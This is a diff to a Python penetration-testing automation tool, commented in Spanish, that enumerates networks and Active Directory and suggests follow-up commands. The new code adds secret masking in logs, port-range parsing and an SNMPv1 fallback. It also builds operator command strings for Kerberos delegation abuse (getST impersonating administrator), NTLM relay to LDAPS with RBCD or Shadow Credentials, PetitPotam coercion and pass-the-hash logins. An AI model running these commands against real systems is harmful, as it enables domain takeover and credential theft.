@@ -141,6 +141,7 @@ Uso:
 import argparse
 import base64
 import concurrent.futures
+import functools
 import hashlib
 import html
 import ipaddress
@@ -163,7 +164,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.36.0"
+__version__ = "2.37.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -828,6 +829,7 @@ def run_capture(cmd, timeout=None, input_text=None, env=None, quiet=False, mask=
     `mask`: cadenas (secretos que van en el argv, p. ej. el 'pass' de 'smbclient -U user%pass') que se
     sustituyen por '***' en la línea que se IMPRIME y se escribe en commands.log (--hide-secrets)."""
     cmd = _ensure_nxc_verbose(cmd)
+    mask = _effective_mask(mask)   # añade los secretos en vuelo si --hide-secrets (ver _effective_mask)
     line = shlex.join(cmd)
     for _m in mask:
         if _m:
@@ -859,9 +861,18 @@ def run_capture(cmd, timeout=None, input_text=None, env=None, quiet=False, mask=
         # el footprint entero del protocolo (auditoría SMB 1.1). Se trata como "no se pudo lanzar".
         warn(f"no pude lanzar '{cmd[0]}': {e}")
         rc, out = None, ""
-    _log_nxc_output(cmd, out)
+    # commands.log y el eco --verbose también se enmascaran: nxc imprime en su línea de éxito la
+    # credencial con la que autenticó ('dom\\user:Password123 (Pwn3d!)' / 'user:<NThash>'), así que
+    # sin esto el secreto acababa en disco (y en un tmux/grabación compartidos) aunque --hide-secrets
+    # esté puesto. Se devuelve `out` SIN enmascarar: los parsers necesitan la salida real; el informe
+    # ya enmascara por su lado (mask()/_mask_out en cada _step).
+    out_log = out
+    for _m in mask:
+        if _m:
+            out_log = out_log.replace(_m, "***").replace(shlex.quote(_m), "***")
+    _log_nxc_output(cmd, out_log)
     if VERBOSE:
-        print(f"{C_GREY}    » {out or '(sin salida)'}{C_RESET}", flush=True)
+        print(f"{C_GREY}    » {out_log or '(sin salida)'}{C_RESET}", flush=True)
     return rc, out
 
 
@@ -897,7 +908,7 @@ def _cmd_label(cmd):
     return " ".join(out)
 
 
-def _run_capture_retry(cmd, timeout=None, quiet=False, retries=1, heartbeat_interval=20):
+def _run_capture_retry(cmd, timeout=None, quiet=False, retries=1, heartbeat_interval=20, mask=()):
     """Como run_capture, pero reintenta si la salida viene COMPLETAMENTE vacía (ni stdout
     ni stderr) — contra un objetivo real, un comando (nxc, ldapsearch…) puede fallar de forma
     TRANSITORIA (timing/latencia de la conexión SMB/LDAP, sobre todo si acaban de correr varias
@@ -936,7 +947,7 @@ def _run_capture_retry(cmd, timeout=None, quiet=False, retries=1, heartbeat_inte
     th.start()
     try:
         t0 = time.monotonic()
-        rc, out = run_capture(cmd, timeout=timeout, quiet=quiet)
+        rc, out = run_capture(cmd, timeout=timeout, quiet=quiet, mask=mask)
         elapsed = time.monotonic() - t0
         tries = 0
         # El reintento es SOLO para el vacío INMEDIATO (glitch transitorio de la conexión: el
@@ -952,7 +963,7 @@ def _run_capture_retry(cmd, timeout=None, quiet=False, retries=1, heartbeat_inte
                 print(f"{C_GREY}      ↳ reintento: la 1ª respuesta vino vacía (posible glitch "
                       f"transitorio del túnel/conexión, no 'sin hallazgos'){C_RESET}", flush=True)
             t0 = time.monotonic()
-            rc, out = run_capture(cmd, timeout=timeout, quiet=quiet)
+            rc, out = run_capture(cmd, timeout=timeout, quiet=quiet, mask=mask)
             elapsed = time.monotonic() - t0
     finally:
         stop.set()
@@ -965,7 +976,7 @@ def _run_capture_retry(cmd, timeout=None, quiet=False, retries=1, heartbeat_inte
 
 
 def _run_capture_progressive(cmd, timeout=1800, stall_timeout=300, poll_interval=2, quiet=False,
-                             heartbeat_interval=20):
+                             heartbeat_interval=20, mask=()):
     """Como run_capture, pero para comandos que en un AD GRANDE pueden tardar mucho de verdad
     (--users/--rid-brute contra cientos o miles de cuentas) y donde un timeout FIJO corta la
     enumeración a mitad sin avisar — reportado en vivo: el operador notó que le faltaba un
@@ -990,7 +1001,11 @@ def _run_capture_progressive(cmd, timeout=1800, stall_timeout=300, poll_interval
     --users/--rid-brute son justo los comandos largos/silenciosos donde más cuesta saber si
     de verdad no hay nada o si nxc se quedó mudo a medio camino."""
     cmd = _ensure_nxc_verbose(cmd)
+    mask = _effective_mask(mask)   # añade los secretos en vuelo si --hide-secrets (ver _effective_mask)
     line = shlex.join(cmd)
+    for _m in mask:   # enmascara el secreto del argv en pantalla y en commands.log (--hide-secrets)
+        if _m:
+            line = line.replace(_m, "***").replace(shlex.quote(_m), "***")
     if not quiet or VERBOSE:
         print(f"{C_GREY}    $ {line}{C_RESET}", flush=True)
     _log(line)
@@ -1049,15 +1064,33 @@ def _run_capture_progressive(cmd, timeout=1800, stall_timeout=300, poll_interval
                  "uso la salida parcial; si hace falta más margen, repite este comando a mano.")
     th.join(timeout=5)
     out = _ANSI_RE.sub("", "".join(lines)).strip()
-    _log_nxc_output(cmd, out)
+    out_log = out
+    for _m in mask:   # mismo motivo que run_capture: nxc hace eco de la credencial en su línea de éxito
+        if _m:
+            out_log = out_log.replace(_m, "***").replace(shlex.quote(_m), "***")
+    _log_nxc_output(cmd, out_log)
     if VERBOSE:
-        print(f"{C_GREY}    » {out or '(sin salida)'}{C_RESET}", flush=True)
+        print(f"{C_GREY}    » {out_log or '(sin salida)'}{C_RESET}", flush=True)
     return proc.returncode, out
 
 
+@functools.lru_cache(maxsize=None)
 def have(tool):
-    """¿Está la herramienta en el PATH?"""
+    """¿Está la herramienta en el PATH? Memoizado: `have`/los resolvers *_bin() (que llaman a
+    `have` por dentro) se consultan cientos de veces por escaneo y el conjunto de binarios NO cambia
+    a mitad de escaneo (el único auto-write es krb5.conf/hosts). La ÚNICA excepción es preflight(),
+    que instala herramientas y revuelve a comprobar: por eso tras instalar se llama a
+    `_invalidate_tool_caches()` (si no, un binario recién instalado seguiría leyéndose como ausente)."""
     return shutil.which(tool) is not None
+
+
+def _invalidate_tool_caches():
+    """Vacía la memoización de have() (y, si en el futuro se memoizan, de los resolvers). Se llama
+    justo después de que preflight() instale algo, para que la recomprobación vea lo recién puesto."""
+    try:
+        have.cache_clear()
+    except AttributeError:   # have monkeypatcheado en tests → no tiene cache_clear, y da igual
+        pass
 
 
 # Binarios de navegador que katana -headless puede reutilizar con -system-chrome. Sin uno,
@@ -1075,6 +1108,14 @@ def _chrome_bin():
         if have(b):
             return b
     return None
+
+
+def _rdp_bin():
+    """Nombre del cliente RDP para los comandos sugeridos: en Kali actual FreeRDP se renombró a
+    `xfreerdp3` (el `xfreerdp` a secas ya no existe en la imagen nueva), pero las cajas con freerdp2
+    aún traen `xfreerdp`. Se prefiere xfreerdp3 si está, con fallback al clásico — así el comando que
+    se enseña funciona en ambas. Solo para STRINGS de operador (sin fallback sudo: basta have())."""
+    return "xfreerdp3" if have("xfreerdp3") else "xfreerdp"
 
 
 def sanitize(s):
@@ -1305,6 +1346,13 @@ def _ad_edge_rules(ip):
         (re.compile(r"delegación SIN RESTRICCIONES"), "authed", "DA", "unconstrained", 3,
          "Delegación sin restricciones: coacciona al DC a autenticarse contra ese equipo y captura su TGT",
          ["# Rubeus monitor en el equipo con delegación + coerción del DC (PrinterBug/PetitPotam)"]),
+        # Constrained delegation CON transición de protocolo, pero SOLO cuando el SPN delegado apunta a
+        # un servicio del DC (lo marca el generador del hallazgo, no esta regex): la delegación a un
+        # miembro NO da Domain Admin, así que la arista solo se añade cuando el texto trae 'hacia un
+        # servicio del DC'. Sin esa coletilla el hallazgo sigue existiendo pero NO entra al grafo.
+        (re.compile(r"delegación RESTRINGIDA.*transición de protocolo.*hacia un servicio del DC"), "authed", "DA", "constrained_pt", 3,
+         "Delegación restringida con transición de protocolo (S4U2Self) hacia un servicio del DC: impersona a un DA sin que la víctima autentique",
+         [f"impacket-getST -spn cifs/DC.DOMINIO -impersonate administrator -dc-ip {ip} 'DOMINIO/CUENTA:HASH_O_PASS'"]),
         (re.compile(r"relay REFLEXIVO viable"), "authed", "DA", "relay_reflexivo", 3,
          "Relay reflexivo (SMB signing off + coerción): sesión como la cuenta de MÁQUINA del equipo (Domain Admin si es un DC)",
          [f"impacket-ntlmrelayx -t smb://{ip} -smb2support   # + coerción del propio equipo"]),
@@ -1479,6 +1527,32 @@ SHOW_SECRETS = True  # --hide-secrets: enmascara con '***' la contraseña/hash R
                      # --hide-secrets no los toca); esto solo controla las VISTAS PREVIAS de
                      # comando con el secreto que TÚ aportaste.
 
+# Scrub central de secretos "en vuelo" para commands.log y el eco --verbose. Muchos comandos meten
+# la credencial en el argv (roasting 'DOM/user:PASS', certipy '-p PASS', mssqlclient 'user:PASS@ip')
+# o nxc la hace ECO en su línea de éxito ('dom\\user:PASS (Pwn3d!)'). El informe ya enmascara por su
+# lado, pero commands.log y el eco de --verbose NO lo hacían: con --hide-secrets el secreto acababa
+# igualmente en disco y en un tmux/grabación compartidos. En vez de hilar un `mask=` por ~30 sitios
+# de llamada, se registran aquí los secretos conocidos (credencial aportada + pool de reutilización)
+# y run_capture/_run_capture_progressive los sustituyen por '***' SOLO cuando --hide-secrets está
+# activo (SHOW_SECRETS=False). La salida que se DEVUELVE va sin tocar: los parsers la necesitan real.
+_INFLIGHT_SECRETS: set = set()
+
+
+def _register_secret(secret):
+    """Registra un secreto (contraseña/hash) para enmascararlo en commands.log y el eco --verbose
+    cuando --hide-secrets esté activo. Ignora vacíos y placeholders. Idempotente (es un set)."""
+    if secret and secret not in ("***", "PASS", "USER"):
+        _INFLIGHT_SECRETS.add(secret)
+
+
+def _effective_mask(mask):
+    """Combina el `mask` explícito de la llamada con los secretos en vuelo registrados, estos
+    últimos solo si --hide-secrets (SHOW_SECRETS=False). Devuelve una tupla de cadenas no vacías."""
+    out = [m for m in mask if m]
+    if not SHOW_SECRETS:
+        out += [s for s in _INFLIGHT_SECRETS if s and s not in out]
+    return tuple(out)
+
 
 def _sec_disp(secret, is_hash=False):
     """Cómo se MUESTRA un secreto (contraseña aportada o hash) en un comando del informe, como el
@@ -1545,8 +1619,9 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
     _NTLM_RESTRICTED_PROTOS añaden '-k'. WinRM es aparte: nxc NO sabe hablar Kerberos por WinRM
     (ver _winrm_ntlm_only_indeterminate — 'nxc winrm … -k' fallaría SIEMPRE con 'only support
     NTLM', así que sugerirlo sería un next-step roto), pero evil-winrm SÍ, vía ticket (no hay flujo
-    de contraseña propio): impacket-getTGT saca el TGT y evil-winrm lo usa con '-K ccache -r REALM'
-    (confirmado en vivo, HTB Voleur, con 'svc_winrm' — y el reloj desincronizado puede tumbar el
+    de contraseña propio): impacket-getTGT saca el TGT y evil-winrm lo usa vía KRB5CCNAME + '-r REALM'
+    (evil-winrm no tiene flag '-K'; lee el ticket del env var — HTB Voleur, 'svc_winrm' — y el reloj
+    desincronizado puede tumbar el
     AS-REQ con KRB_AP_ERR_SKEW: 'sudo ntpdate' antes lo arregla, igual que en
     _nxc_kerberos_retry_cmd). Puro → testeable sin red."""
     u = user or "USER"
@@ -1563,8 +1638,9 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
                        else f"impacket-getTGT {dom}/{uq}:{_url_sec(secret)}")
             return (f"{tgt_cmd}   # si falla con KRB_AP_ERR_SKEW (reloj desincronizado): sudo ntpdate {ip}\n"
                     f"export KRB5CCNAME={u}.ccache\n"
-                    f"evil-winrm -i {target} -u {uq} -r {dom.upper()} -K {u}.ccache   # shell por WinRM vía "
-                    "Kerberos (NTLM restringido en el DC; nxc winrm NO sabe hablar Kerberos, usa el ticket)")
+                    f"evil-winrm -i {target} -r {dom.upper()}   # shell por WinRM vía Kerberos: evil-winrm "
+                    "lee el ticket de KRB5CCNAME (ya exportado) — NO existe un flag '-K'/'-u' aquí (el "
+                    "principal sale del ticket; NTLM restringido en el DC y nxc winrm no habla Kerberos)")
         return f"evil-winrm -i {ip} -u {uq} {auth}   # shell interactiva por WinRM con la credencial confirmada"
     if np == "smb":
         if use_krb:
@@ -1579,16 +1655,21 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
     if np == "rdp":
         # pass-the-hash en xfreerdp es '/pth:<NT>' (no '/p::<hash>', que se manda como contraseña literal)
         _rdp_auth = f"/pth:{hv}" if is_hash else f"/p:{sec}"
-        return f"xfreerdp /u:{uq} {_rdp_auth} /v:{ip}" + (f":{port}" if port and port != 3389 else "") + " +clipboard /cert:ignore   # escritorio remoto con la credencial confirmada"
+        return f"{_rdp_bin()} /u:{uq} {_rdp_auth} /v:{ip}" + (f":{port}" if port and port != 3389 else "") + " +clipboard /cert:ignore   # escritorio remoto con la credencial confirmada"
     if np == "ftp":
         return f"ftp {ip}" + (f" {port}" if port and port != 21 else "") + f"   # login {u}: revisa/descarga ficheros (get), y prueba subida (put) si el server lo permite"
     if np == "mssql":
         if use_krb:
             _mdom = domain or "DOMINIO"
             _mtgt = dc_host or ip
-            return (f"impacket-mssqlclient -k {_mdom}/{uq}@{_mtgt}" + (f" -dc-ip {ip}" if dc_host else "")
+            # -k sin KRB5CCNAME previo necesita la credencial EN la línea para pedir el TGT: sin ':pass'
+            # ni '-hashes :NT' impacket no consigue ticket y aborta (el comentario decía 'con la MISMA
+            # contraseña' pero no la incluía). Password → inline en el target; hash → '-hashes :NT'.
+            _mspec = f"{_mdom}/{uq}@{_mtgt}" if is_hash else f"{_mdom}/{uq}:{_url_sec(secret)}@{_mtgt}"
+            _mcred = f" -hashes :{hv}" if is_hash else ""
+            return (f"impacket-mssqlclient -k {_mspec}{_mcred}" + (f" -dc-ip {ip}" if dc_host else "")
                     + (f" -port {port}" if port and port != 1433 else "")
-                    + "   # Kerberos (NTLM restringido en el DC) — pide el TGT con la MISMA contraseña, usa el krb5.conf propio")
+                    + "   # Kerberos (NTLM restringido en el DC): -k pide el TGT con esta MISMA credencial (sin ella no hay ticket), usa el krb5.conf propio")
         return f"impacket-mssqlclient {uq}:{_url_sec(secret)}@{ip}" + (f" -port {port}" if port and port != 1433 else "") + "   # -> enable_xp_cmdshell; xp_cmdshell 'whoami' (RCE si eres sysadmin)"
     if np == "mysql":
         return f"mysql -h {ip}" + (f" -P {port}" if port and port != 3306 else "") + f" -u {uq} -p   # SHOW DATABASES; según secure_file_priv: LOAD_FILE()/INTO OUTFILE"
@@ -1617,23 +1698,39 @@ def _mask_out(text, secret):
 
 def _nmap_run(cmd, timeout, outfile):
     """Lanza nmap, o —con --resume— reutiliza el XML existente si ya está y parsea,
-    para no repetir un escaneo lento (-p-, -sV…) al iterar sobre la misma caja."""
-    if RESUME and Path(outfile).is_file() and parse_nmap_xml(outfile) is not None:
-        print(f"{C_GREY}    $ [--resume] reutilizo el nmap existente: {outfile}{C_RESET}", flush=True)
-        return
+    para no repetir un escaneo lento (-p-, -sV…) al iterar sobre la misma caja.
+    Devuelve el dict YA parseado cuando reutiliza un XML válido bajo --resume (así el llamante no
+    vuelve a parsear el MISMO fichero — era un doble parse en la ruta caliente de --resume); None si
+    hubo que escanear de verdad, y entonces el llamante parsea el XML recién escrito."""
+    if RESUME and Path(outfile).is_file():
+        _cached = parse_nmap_xml(outfile)
+        if _cached is not None:
+            print(f"{C_GREY}    $ [--resume] reutilizo el nmap existente: {outfile}{C_RESET}", flush=True)
+            return _cached
     _TLS.nmap_fresh_scan = True   # bajo --resume: hubo que re-escanear de verdad (XML ausente/corrupto) —
                                   # run_one() lo usa para NO reutilizar footprint/creds/searchsploit viejos
                                   # (los puertos/servicios pueden haber cambiado de verdad)
     run(cmd, timeout=timeout, outfile=outfile)
+    return None
 
 
 def _parse_ports(s):
     """'PUERTO[,PUERTO...]' → lista de ints válidos (1-65535), sin duplicados, ordenada.
-    Un token inválido se avisa y se descarta (nunca rompe el escaneo)."""
+    Acepta rangos estilo nmap ('8000-8100') y listas mixtas ('80,443,8000-8100'): memoria
+    muscular de nmap que antes se descartaba → provocaba un barrido completo cuando el operador
+    creía haber acotado el alcance. Un token inválido se avisa y se descarta (nunca rompe el escaneo)."""
     out = []
     for tok in (s or "").split(","):
         tok = tok.strip()
         if not tok:
+            continue
+        if "-" in tok:   # rango estilo nmap 'A-B'
+            a, _, b = tok.partition("-")
+            a, b = a.strip(), b.strip()
+            if a.isdigit() and b.isdigit() and 1 <= int(a) <= int(b) <= 65535:
+                out.extend(range(int(a), int(b) + 1))
+                continue
+            warn(f"--port: '{tok}' no es un rango válido (A-B con 1≤A≤B≤65535), lo ignoro.")
             continue
         if not tok.isdigit() or not (1 <= int(tok) <= 65535):
             warn(f"--port: '{tok}' no es un puerto válido (1-65535), lo ignoro.")
@@ -1723,8 +1820,14 @@ def host_discovery(sweep_specs, source_port=None):
           "un -p- de 65535 puertos por host es carísimo; barrer primero quién responde evita "
           "escanear fantasmas (en una /24 con 50 vivas, ahorra 200 escaneos completos)")
     rc, out = run_capture(cmd, timeout=600)
-    if rc is None and not out:
-        warn("el ping-sweep no llegó a correr (¿nmap en el PATH?); sigo sin filtrar."); return None
+    if rc is None:
+        # rc is None = timeout (con o SIN salida parcial) o nmap ni arrancó: en los tres casos la
+        # cobertura del barrido es INCOMPLETA. Si nmap agotó los 600s tras emitir solo parte del
+        # -oG, `out` trae un subconjunto de las vivas; podar por ese set truncado descartaría como
+        # "muertas" todas las IPs que aún no había sondeado — y jamás se escanearían (#P0). Ante
+        # cualquier rc None NO filtramos: escanear de más es lento, escanear de menos pierde la box.
+        warn("el ping-sweep quedó incompleto (timeout o nmap no arrancó); sigo SIN filtrar hosts.")
+        return None
     return _parse_sweep_up(out)
 
 
@@ -1752,8 +1855,9 @@ def fast_ports(ip, nmapdir, min_rate, top, stealth=False, source_port=None, port
     phase(f"Fase 1 — descubrimiento de puertos ({label}){tag}",
           "un escaneo de los 65535 puertos revela TODO lo que escucha; los servicios jugosos suelen estar en puertos altos no estándar"
           if not ports else "ya sabes el puerto (p. ej. un lab con un puerto aleatorio dado) → nos saltamos el barrido completo")
-    _nmap_run(cmd, 3600 if (stealth or tunnel) else 1200, prefix + ".xml")
-    parsed = parse_nmap_xml(prefix + ".xml")
+    parsed = _nmap_run(cmd, 3600 if (stealth or tunnel) else 1200, prefix + ".xml")
+    if parsed is None:   # escaneo fresco → parsea el XML recién escrito (bajo --resume ya vino parseado)
+        parsed = parse_nmap_xml(prefix + ".xml")
     if parsed is None:
         err("Fase 1 falló (nmap sin salida válida)."); return None
     nums = sorted(p["port"] for p in parsed["ports"])
@@ -1790,8 +1894,8 @@ def deep_scan(ip, ports, nmapdir, scripts, tag, script_timeout, host_timeout=Non
     if host_timeout:
         cmd += ["--host-timeout", host_timeout]
     cmd += ["-oA", prefix, ip]
-    _nmap_run(cmd, 4800 if (stealth or tunnel) else 2400, prefix + ".xml")
-    return parse_nmap_xml(prefix + ".xml")
+    parsed = _nmap_run(cmd, 4800 if (stealth or tunnel) else 2400, prefix + ".xml")
+    return parsed if parsed is not None else parse_nmap_xml(prefix + ".xml")
 
 
 def merge_scripts(base, extra):
@@ -1826,8 +1930,9 @@ def udp_scan(ip, nmapdir, stealth=False, source_port=None, tunnel=False):
           "servicios críticos (DNS, SNMP, IPMI, TFTP) hablan UDP y un escaneo TCP no los ve; "
           "se hace aquí, justo tras la Fase 2 y antes del banner grabbing/footprinting, para "
           "que si aparece SNMP o IPMI por UDP, la Fase 5 ya los tenga disponibles")
-    _nmap_run(cmd, 900, prefix + ".xml")
-    parsed = parse_nmap_xml(prefix + ".xml")
+    parsed = _nmap_run(cmd, 900, prefix + ".xml")
+    if parsed is None:   # escaneo fresco → parsea el XML recién escrito
+        parsed = parse_nmap_xml(prefix + ".xml")
     return parsed["ports"] if parsed else []
 
 
@@ -2471,7 +2576,11 @@ def fuzz_dirs(ip, p, wordlists, ext, webdir, stealth=False, proxy=None, hostname
 _SENSITIVE_PATH_RX = re.compile(r"(?i)(\.git|\.env\b|backup|/api/|admin|config|\.sql\b|\.bak\b)")
 
 
-def _ffuf_hit_findings(port, hits, max_list=5, partial=None):
+_BACKUP_EXTS = (".bak", ".old", ".save", ".swp", "~", ".zip", ".tar.gz", ".orig", ".1", ".txt")
+_DYNFILE_RX = re.compile(r"\.(php[0-9]?|aspx?|jspx?|cfm|cgi|pl|py|rb|do|action)$", re.I)
+
+
+def _ffuf_hit_findings(port, hits, max_list=5, partial=None, base_url=None):
     """Hallazgos a partir de los hits de ffuf de un puerto: antes solo se enseñaban en la tabla
     pasiva de 'Fuzzing web/vhosts' del informe (sin severidad, invisible para Quick Wins /
     Hallazgos accionables) — caso real: ffuf encontró '/retro' (única ruta no trivial del sitio
@@ -2497,6 +2606,19 @@ def _ffuf_hit_findings(port, hits, max_list=5, partial=None):
         int_s = ", ".join(f"/{h['path']}" for h in interesting[:max_list])
         out.append(("media", f"ffuf {port}: {len(interesting)} ruta(s) con pinta interesante — {int_s}"
                              + (" …" if len(interesting) > max_list else "")))
+    # Barrido de copias de respaldo sobre SOLO los ficheros dinámicos hallados (no wordlist×ext): un
+    # index.php.bak / web.config.old / login.aspx~ revela el código fuente y, con él, credenciales de
+    # BD / machineKey / claves de API. Acotado a los primeros ficheros, read-only (curl GET).
+    _dyn = [h.get("path") or "" for h in hits if _DYNFILE_RX.search(h.get("path") or "")]
+    if _dyn:
+        _base = (base_url or f"http://HOST:{port}/").rstrip("/") + "/"
+        _flist = " ".join(shlex.quote(d) for d in _dyn[:6])
+        _exts = " ".join(_BACKUP_EXTS)
+        out.append(("media",
+            f"ffuf {port}: {len(_dyn)} fichero(s) dinámico(s) hallado(s) — barre copias de respaldo "
+            f"(código fuente/credenciales): "
+            f"for f in {_flist}; do for e in {_exts}; do "
+            f"curl -s -o /dev/null -w \"%{{http_code}} {_base}$f$e\\n\" {shlex.quote(_base)}\"$f$e\"; done; done"))
     return out
 
 
@@ -3328,6 +3450,8 @@ def classify(p):
         return "elastic"
     if n == "memcached" or port == 11211:
         return "memcached"
+    if n in ("zookeeper",) or port == 2181:
+        return "zookeeper"
     if n == "couchdb" or port in (5984, 6984):
         return "couchdb"
     if n in ("java-rmi", "rmiregistry") or port in (1099, 1098):
@@ -4786,6 +4910,28 @@ def _parse_constrained_deleg(out):
     return accts
 
 
+def _spn_targets_dc(targets, dc_host):
+    """¿Algún SPN delegado apunta a un servicio EXCLUSIVO de DC (ldap/gc) o al propio host del DC
+    conocido (cifs/host/… contra el FQDN o el nombre corto del DC)? Decide si la delegación restringida
+    CON transición de protocolo da realmente Domain Admin (solo entonces entra al grafo de ataque). Es
+    CONSERVADOR a propósito: si no se puede PROBAR que el destino es el DC, devuelve False — la
+    delegación a un servidor miembro NO escala a DA, y sobrestimar ahí fabricaría un 'camino a DA' falso.
+    Puro → testeable sin red."""
+    dc = (dc_host or "").strip().lower().rstrip(".")
+    dc_short = dc.split(".")[0] if dc else ""
+    for t in targets:
+        t = (t or "").strip().lower()
+        if "/" not in t:
+            continue
+        svc, _, rest = t.partition("/")
+        hostpart = rest.split("/")[0].split(":")[0].rstrip(".")   # quita instancia/puerto del SPN
+        if svc in ("ldap", "gc"):   # servicios que SOLO viven en un DC → siempre cuenta
+            return True
+        if dc_short and hostpart and hostpart.split(".")[0] == dc_short:
+            return True
+    return False
+
+
 # Windows FILETIME → epoch unix. pwdLastSet/lastLogonTimestamp/accountExpires se guardan como
 # intervalos de 100 ns desde 1601-01-01 UTC; 11644473600 son los segundos entre esa época y la
 # unix (1970-01-01). Se usa para edades de contraseña (ver _parse_stale_computers). Documentado
@@ -6065,10 +6211,15 @@ def fp_smb(ip, ports, services, host, deep, base=None):
                   note="¿está el servicio WebClient (cliente WebDAV) activo? Vector de coacción NTLM alternativo "
                        "al spooler/EFSR: fuerza al equipo a autenticarse por HTTP en vez de SMB")
             if webdav_on:
-                res["findings"].append(("media",
-                    "SMB: servicio WebClient (WebDAV) activo — superficie de coacción NTLM alternativa: "
-                    "'coercer coerce' con un listener HTTP (no SMB) puede forzar al equipo a autenticarse "
-                    "contra un servidor WebDAV propio, sin depender del spooler ni de MS-EFSR"))
+                _wd_f = ("SMB: servicio WebClient (WebDAV) activo — superficie de coacción NTLM alternativa: "
+                         "fuerza al equipo a autenticarse por HTTP (no SMB), lo que SALTA la firma SMB (el "
+                         "bloqueo habitual del relay). La autenticación va HTTP→LDAP, así que solo la pararía "
+                         "la firma/channel-binding de LDAP (apagados por defecto) → relay a LDAPS = RBCD / Shadow Credentials")
+                res["findings"].append(("alta", _wd_f))
+                _attach_cmd(res, _wd_f, [
+                    "ntlmrelayx.py -t ldaps://DC_FQDN --delegate-access -smb2support   # relay HTTP→LDAPS: configura RBCD sobre el host coaccionado (auto-crea equipo si MachineAccountQuota>0) → getST -impersonate administrator",
+                    "ntlmrelayx.py -t ldaps://DC_FQDN --shadow-credentials --shadow-target 'HOST$' -smb2support   # alternativa: Shadow Credentials sobre el host → su hash NT por PKINIT",
+                    f"# dispara en paralelo la coacción por HTTP: petitpotam.py -u USER -p PASS -d DOMINIO 'TU_IP@80/x' {ip}   (el '@80' fuerza WebDAV/HTTP; el WebClient de {ip} autentica contra ti) — paso MANUAL/activo"])
         else:
             res["findings"].append(("info",
                 "SMB: Samba detectado (banner 'Samba smbd') — me salto ms17-010/SMBGhost/webdav: son "
@@ -7038,6 +7189,11 @@ _SNMP_OIDS = [
     ("1.3.6.1.2.1.25.6.3.1.2", "software instalado"),
     ("1.3.6.1.4.1.77.1.2.25", "usuarios Windows (LanMgr)"),
     ("1.3.6.1.2.1.6.13.1.3", "puertos TCP locales en escucha"),
+    # NET-SNMP-EXTEND-MIB: comandos 'extend'/'exec' configurados en snmpd.conf — ruta+args del
+    # comando (nsExtendCommand) y su salida (nsExtendOutputFull). A veces traen scripts jugosos o
+    # credenciales, y si el daemon permite escritura pueden ser un vector de RCE (HTB-típico).
+    ("1.3.6.1.4.1.8072.1.3.2.2.1.2", "comandos NET-SNMP extend/exec configurados (ruta+args; a veces credenciales/scripts)"),
+    ("1.3.6.1.4.1.8072.1.3.2.3.1.2", "salida completa de los comandos NET-SNMP extend configurados"),
 ]
 
 
@@ -7045,20 +7201,23 @@ _SNMP_OIDS = [
 _ONESIXTYONE_RE = re.compile(r"^\S+\s+\[([^\]]*)\]", re.M)
 
 
-def _snmp_walk_juicy(res, ip, comm):
+def _snmp_walk_juicy(res, ip, comm, ver="-v2c"):
     """Walk dirigido a los OIDs jugosos con la community dada (procesos y sus argumentos
-    —a veces con credenciales—, software, usuarios, puertos) y marca si aparecen secretos."""
+    —a veces con credenciales—, software, usuarios, puertos) y marca si aparecen secretos.
+    `ver` es la versión de SNMP que respondió ('-v2c' o '-v1'): un agente solo-v1 (impresoras,
+    Cisco viejo) ignora en silencio las peticiones v2c, así que el walk tiene que usar la misma."""
     for oid, desc in _SNMP_OIDS:
         # -On: OIDs NUMÉRICOS (man snmpcmd). Sin él net-snmp imprime 'iso.3.6…' o 'HOST-RESOURCES-MIB::…'
         # y _parse_snmp_loot (que busca '1.3.6.1.…') no casa nada.
-        rc, o2 = run_capture(["snmpwalk", "-v2c", "-On", "-c", comm, "-t", "3", "-r", "1", ip, oid], timeout=40)
+        rc, o2 = run_capture(["snmpwalk", ver, "-On", "-c", comm, "-t", "3", "-r", "1", ip, oid], timeout=40)
         vb = [l for l in o2.splitlines() if "=" in l]
-        _step(res, f"snmpwalk -v2c -On -c {comm} {ip} {oid}", bool(vb), o2, note=desc)
+        _step(res, f"snmpwalk {ver} -On -c {comm} {ip} {oid}", bool(vb), o2, note=desc)
         if "parámetros" in desc and re.search(r"(?i)(pass|pwd|secret|\s-p\s|/user:)", o2):
             _spc_f = f"SNMP: posibles credenciales en los parámetros de procesos (community '{comm}', OID …25.4.2.1.5)"
             res["findings"].append(("alta", _spc_f))
+            _bulk = "snmpbulkwalk -v2c" if ver == "-v2c" else "snmpwalk -v1"   # GETBULK no existe en SNMPv1
             _attach_cmd(res, _spc_f, [
-                f"snmpbulkwalk -v2c -c {comm} {ip} 1.3.6.1.2.1.25.4.2.1.5 | grep -iE 'pass|pwd|secret| -p |/user:|/P:'"
+                f"{_bulk} -c {comm} {ip} 1.3.6.1.2.1.25.4.2.1.5 | grep -iE 'pass|pwd|secret| -p |/user:|/P:'"
                 "   # lee los argumentos completos de los procesos: a veces traen user/pass en claro en la línea de comandos"])
 
 
@@ -7073,16 +7232,24 @@ def _snmp_find_community(res, ip, deep=True):
     ok = _snmp_ok(out)
     _step(res, f"snmpwalk -v2c -c public {ip} 1.3.6.1.2.1.1.1.0", ok, out, note="¿responde la community 'public'?")
     if ok:
-        return "public"
+        return "public", "-v2c"
+    # Fallback SNMPv1: un agente que solo habla v1 (impresoras, Cisco/switches viejos) IGNORA en
+    # silencio las peticiones v2c, así que 'public' parecería no responder aunque esté abierto de par
+    # en par. Se reintenta la misma 'public' por -v1 antes de dar por perdida la vía fácil.
+    rc1, out1 = run_capture(["snmpwalk", "-v1", "-c", "public", "-t", "3", "-r", "1", ip, "1.3.6.1.2.1.1.1.0"], timeout=20)
+    if _snmp_ok(out1):
+        _step(res, f"snmpwalk -v1 -c public {ip} 1.3.6.1.2.1.1.1.0", True, out1,
+              note="la community 'public' solo responde por SNMPv1 (agente solo-v1: impresora/Cisco viejo)")
+        return "public", "-v1"
     if not deep:
-        res["next"].append(f"onesixtyone -c {SNMP_WORDLIST} {ip}   # 'public' no respondió — repite con --aggressive para que lo pruebe solo, o a mano")
-        return None
+        res["next"].append(f"onesixtyone -c {SNMP_WORDLIST} {ip}   # 'public' no respondió (ni v2c ni v1) — repite con --aggressive para que lo pruebe solo, o a mano")
+        return None, "-v2c"
     if not have("onesixtyone"):
         res["missing"].append("onesixtyone")
-        return None
